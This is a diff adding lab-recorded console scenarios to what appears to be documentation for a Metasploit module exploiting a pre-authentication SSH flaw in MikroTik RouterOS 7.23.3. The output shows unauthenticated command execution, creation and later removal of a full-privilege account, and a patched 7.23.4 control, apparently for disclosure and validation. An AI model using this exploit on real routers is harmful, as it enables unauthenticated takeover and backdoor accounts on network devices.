@@ -108,8 +108,171 @@ command legitimately takes longer.
 
 ## Scenarios
 
-A maintainer must add a human-recorded console scenario before submission.
-The implementation has been exercised against CHR 7.23.3 and 7.23.4; the
-working lab handoff contains the captured validation results.
+The following console output was recorded on 2026-12-16 against official,
+unmodified x86-64 CHR images running under QEMU 8.2.2 with TCG. The vulnerable
+7.23.3 guest used forwarded SSH port 22273, and the patched 7.23.4 control used
+port 22274. The lab host address has been replaced with `192.0.2.10`, and the
+temporary account password has been redacted. The account was removed before
+the test finished.
+
+### RouterOS CHR 7.23.3 - command execution
+
+```text
+resource (stdin)> use auxiliary/admin/networking/mikrotik_mikrotrick_ssh
+[*] Setting default action Execute - view all 2 actions with the show actions command
+resource (stdin)> set VERBOSE true
+VERBOSE => true
+resource (stdin)> set RHOST 192.0.2.10
+RHOST => 192.0.2.10
+resource (stdin)> set RPORT 22273
+RPORT => 22273
+resource (stdin)> check
+[+] 192.0.2.10:22273 - The target is vulnerable. Executed a RouterOS command without authentication; version 7.23.3
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target is vulnerable. Executed a RouterOS command without authentication; version 7.23.3
+[+] RouterOS command completed:
+uptime: 39m42s
+version: 7.23.3 (stable)
+build-time: 2026-07-30 11:17:12
+factory-software: 7.1
+free-memory: 301.7MiB
+total-memory: 512.0MiB
+cpu: QEMU
+cpu-count: 1
+cpu-frequency: 2300MHz
+cpu-load: 78%
+free-hdd-space: 69.2MiB
+total-hdd-space: 89.2MiB
+write-sect-since-reboot: 1136
+write-sect-total: 1136
+architecture-name: x86_64
+board-name: CHR QEMU Ubuntu 24.04 PC v2 (i440FX + PIIX, arch_caps
+fix, 1996)
+platform: MikroTik
+[*] Auxiliary module execution completed
+resource (stdin)> set CMD /system
+CMD => /system
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target is vulnerable. Executed a RouterOS command without authentication; version 7.23.3
+[+] RouterOS command completed without output
+[*] Auxiliary module execution completed
+resource (stdin)> set AutoCheck false
+AutoCheck => false
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[!] AutoCheck is disabled, proceeding with exploitation
+[+] RouterOS command completed without output
+[*] Auxiliary module execution completed
+resource (stdin)> set CMD :put [/system resource get version]
+CMD => :put [/system resource get version]
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[!] AutoCheck is disabled, proceeding with exploitation
+[+] RouterOS command completed:
+7.23.3 (stable)
+[*] Auxiliary module execution completed
+```
+
+### RouterOS CHR 7.23.3 - account creation and cleanup
+
+```text
+resource (stdin)> set AutoCheck true
+AutoCheck => true
+resource (stdin)> set ACTION AddUser
+ACTION => AddUser
+resource (stdin)> set NEW_USERNAME antoine_little
+NEW_USERNAME => antoine_little
+resource (stdin)> set NEW_PASSWORD [REDACTED]
+NEW_PASSWORD => [REDACTED]
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target is vulnerable. Executed a RouterOS command without authentication; version 7.23.3
+[+] Created full-privilege RouterOS account "antoine_little" with password "[REDACTED]"
+[*] Remove it when finished with: /user remove [find where name="antoine_little"]
+[*] Auxiliary module execution completed
+[*] resource (stdin)> Ruby Code (813 bytes)
+[*] Verifying ordinary SSH password authentication for "antoine_little"
+[+] Authenticated SSH returned:
+7.23.3 (stable)
+full
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target is vulnerable. Executed a RouterOS command without authentication; version 7.23.3
+[-] Auxiliary aborted due to failure: bad-config: The RouterOS account "antoine_little" already exists; select another NEW_USERNAME
+[*] Auxiliary module execution completed
+resource (stdin)> set ACTION Execute
+ACTION => Execute
+resource (stdin)> set CMD /user remove [find where name="antoine_little"]
+CMD => /user remove [find where name=antoine_little]
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target is vulnerable. Executed a RouterOS command without authentication; version 7.23.3
+[+] RouterOS command completed without output
+[*] Auxiliary module execution completed
+resource (stdin)> set ACTION AddUser
+ACTION => AddUser
+resource (stdin)> set AutoCheck false
+AutoCheck => false
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[!] AutoCheck is disabled, proceeding with exploitation
+[+] Created full-privilege RouterOS account "antoine_little" with password "[REDACTED]"
+[*] Remove it when finished with: /user remove [find where name="antoine_little"]
+[*] Auxiliary module execution completed
+[*] resource (stdin)> Ruby Code (31 bytes)
+[*] Verifying ordinary SSH password authentication for "antoine_little"
+[+] Authenticated SSH returned:
+7.23.3 (stable)
+full
+resource (stdin)> set ACTION Execute
+ACTION => Execute
+resource (stdin)> set CMD /user remove [find where name="antoine_little"]
+CMD => /user remove [find where name=antoine_little]
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[!] AutoCheck is disabled, proceeding with exploitation
+[+] RouterOS command completed without output
+[*] Auxiliary module execution completed
+resource (stdin)> set CMD :put [:len [/user find where name="antoine_little"]]
+CMD => :put [:len [/user find where name=antoine_little]]
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[!] AutoCheck is disabled, proceeding with exploitation
+[+] RouterOS command completed:
+0
+[*] Auxiliary module execution completed
+```
+
+### RouterOS CHR 7.23.4 - patched control
+
+```text
+resource (stdin)> set CMD :put [/system resource get version]
+CMD => :put [/system resource get version]
+resource (stdin)> check
+[+] 192.0.2.10:22273 - The target is vulnerable. Executed a RouterOS command without authentication; version 7.23.3
+resource (stdin)> set RPORT 22274
+RPORT => 22274
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[!] AutoCheck is disabled, proceeding with exploitation
+[-] Auxiliary aborted due to failure: not-vulnerable: The RouterOS SSH exploit was rejected: RouterOS rejected the pre-authentication rekey: disconnected:  (2)
+[*] Auxiliary module execution completed
+resource (stdin)> set AutoCheck true
+AutoCheck => true
+resource (stdin)> check
+[*] 192.0.2.10:22274 - The target is not exploitable. RouterOS rejected the pre-authentication rekey: disconnected:  (2)
+resource (stdin)> run
+[*] Running module against 192.0.2.10
+[*] Running automatic check ("set AutoCheck false" to disable)
+[-] Auxiliary aborted due to failure: not-vulnerable: The target is not exploitable. RouterOS rejected the pre-authentication rekey: disconnected:  (2) "set ForceExploit true" to override check result.
+[*] Auxiliary module execution completed
+```
 
 [poc]: https://github.com/digiprosec/MicroTrick/blob/c6791b243ad89902ee270f9a96cfcb04bea9d432/poc_mikrotrick.py
